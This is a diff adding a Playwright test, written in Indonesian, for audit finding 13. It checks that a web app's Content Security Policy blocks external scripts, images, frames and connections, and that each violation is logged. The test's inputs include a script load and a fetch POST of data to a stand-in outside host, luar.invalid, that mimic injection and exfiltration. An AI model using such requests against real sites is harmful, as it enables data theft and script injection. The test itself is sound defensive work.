@@ -31,3 +31,30 @@ test("penjaga peramban mencatat galat tak tertangkap, galat konsol, dan aset yan
   await expect.poll(() => galat.length).toBe(3);
   expect(galat[2]).toContain("/_next/static/berkas-yang-tidak-ada.js");
 });
+
+test("audit temuan 13: peramban menolak skrip, gambar, bingkai, dan sambungan ke asal lain, dan penjaga mencatat tiap penolakan", async ({ context, page }) => {
+  const galat = pantauGalat(context);
+  // Bila kebijakannya bocor, permintaan ke luar tetap tidak pernah meninggalkan mesin ini.
+  await page.route(/^https:\/\/luar\.invalid\//, (rute) => rute.abort());
+  await page.goto("/");
+  expect(galat).toEqual([]);
+
+  const ditolak = await page.evaluate(async () => {
+    const pelanggaran: string[] = [];
+    document.addEventListener("securitypolicyviolation", (e) => pelanggaran.push(e.effectiveDirective));
+    const skrip = document.createElement("script");
+    skrip.src = "https://luar.invalid/x.js";
+    const gambar = document.createElement("img");
+    gambar.src = "https://luar.invalid/x.png";
+    const bingkai = document.createElement("iframe");
+    bingkai.src = "https://luar.invalid/";
+    document.body.append(skrip, gambar, bingkai);
+    await fetch("https://luar.invalid/kirim", { method: "POST", body: "data" }).catch(() => undefined);
+    await new Promise((selesai) => setTimeout(selesai, 300));
+    return pelanggaran.sort();
+  });
+  expect(ditolak).toEqual(["connect-src", "frame-src", "img-src", "script-src-elem"]);
+
+  // Tiap penolakan tercetak di konsol, jadi halaman yang kelak memuat sesuatu dari luar menggagalkan tesnya.
+  await expect.poll(() => galat.filter((baris) => /Content Security Policy/i.test(baris)).length).toBeGreaterThanOrEqual(4);
+});
